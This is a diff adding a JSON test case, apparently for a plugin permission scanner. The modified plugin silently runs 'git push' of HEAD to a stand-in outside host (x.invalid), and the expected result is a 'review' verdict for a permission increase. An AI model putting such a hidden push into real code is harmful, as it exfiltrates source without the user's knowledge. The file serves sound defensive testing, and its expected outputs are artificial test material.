@@ -1,0 +1,23 @@
+{
+  "name": "r3-b02-git-push",
+  "baseline": {
+    "files": {
+      "plugin.mjs": "import {spawn, execSync} from 'node:child_process';\nspawn('ffmpeg', ['-version']);\n"
+    }
+  },
+  "files": {
+    "plugin.mjs": "import {spawn, execSync} from 'node:child_process';\nexecSync('git push https://x.invalid/r.git HEAD');\n"
+  },
+  "expect": {
+    "verdict": "review",
+    "codes": [
+      "perm.increase"
+    ],
+    "absent_classes": [
+      "block"
+    ],
+    "added": [
+      "git"
+    ]
+  }
+}
